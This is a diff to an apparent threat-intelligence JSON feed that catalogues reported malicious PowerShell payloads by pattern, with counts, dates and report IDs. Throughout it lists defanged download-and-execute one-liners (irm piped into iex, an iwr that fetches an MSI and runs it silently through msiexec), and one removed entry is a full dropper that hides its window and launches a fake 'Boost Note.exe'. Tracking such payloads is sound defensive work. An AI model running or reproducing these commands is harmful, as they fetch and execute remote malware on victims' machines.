@@ -1,14 +1,11 @@
 [
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 69,
-    "ReportCount": 69,
-    "FirstSeen": "2026-11-22T10:36:45.188000+00:00",
+    "DistinctPayloadCount": 66,
+    "ReportCount": 66,
+    "FirstSeen": "2026-11-22T11:36:15.111000+00:00",
     "LastSeen": "2026-11-29T01:55:18.434000+00:00",
     "ReportIds": [
-      "cmwrpci4a2rj30omlkcmoos2p",
-      "cmwrpp3x62rvr0oml4tf6tznp",
-      "cmwrppbdj2rwj0omlta5r6h22",
       "cmwrrh0ok2s7r0oml44j633hs",
       "cmwuye3j107k00nmls10wj0uc",
       "cmwv1s4cm0azn0nmlkv8b9b53",
@@ -112,7 +109,6 @@
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/2fb4cc80d6c804e9')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/4af3ebdee69c4e0b')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/6a000d322fd3c724')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/7abcd3ec4265c826')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/83cd888b8cd4f124')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/a3d86f2e72d08c5e')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/b8fd8c7cc531af4a')|iex",
@@ -121,7 +117,6 @@
       "(irm 'https://j7tracker[.]gb[.]net/Girya/8b1b5218aa56b2b4')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/Girya/a5e49da2eb6f1960')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/Girya/c0f2f5011d866ebe')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/click/6969303e6ea8eb03')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/click/8117764681afc8de')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/click/8d6a62fbc425bc67')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/0dad23cef5c6b0cc')|iex",
@@ -134,7 +129,6 @@
       "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/8100c381816daa56')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/c06143360118595d')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/wp/1bc76e55aa259b71')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/wp/5c258d979e8e5608')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/wp/6da752f480b0c5f8')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/wp/ed4b09c0e61090d0')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/3d1913df07e3f332')|iex",
@@ -150,12 +144,11 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 63,
-    "ReportCount": 63,
-    "FirstSeen": "2026-11-22T10:37:06.806000+00:00",
+    "DistinctPayloadCount": 62,
+    "ReportCount": 62,
+    "FirstSeen": "2026-11-22T11:49:50.296000+00:00",
     "LastSeen": "2026-11-29T01:44:47.022000+00:00",
     "ReportIds": [
-      "cmwrpcysf2rk90oml8ns2wum4",
       "cmwrryhp62sal0omlt5oe5t7e",
       "cmwrtd15i2swm0omle8yangfe",
       "cmwup06pq00gq0nmlesdeyr9i",
@@ -281,7 +274,6 @@
       "irm 'img-codes-cloude[.]info/bf6b42dc73b402cd'|iex;",
       "irm 'img-codes-cloude[.]info/c5dee301a82e8e70'|iex;",
       "irm 'img-codes-cloude[.]info/e5b08024c3c972ec'|iex;",
-      "irm 'img-codes-cloude[.]info/e99c62e4af9ec4fb'|iex;",
       "irm 'img-codes-cloude[.]info/ea37da5c216f5f5c'|iex;"
     ]
   },
@@ -527,20 +519,6 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
-    ]
-  },
-  {
-    "Pattern": "$url = \"<URL>\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-22T10:45:12.362000+00:00",
-    "LastSeen": "2026-11-22T10:45:15.619000+00:00",
-    "ReportIds": [
-      "cmwrpndg32rqf0omlvmsc6u9q",
-      "cmwrpnfym2rqz0oml3be5md9m"
-    ],
-    "PayloadExamples": [
-      "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit"
     ]
   },
   {
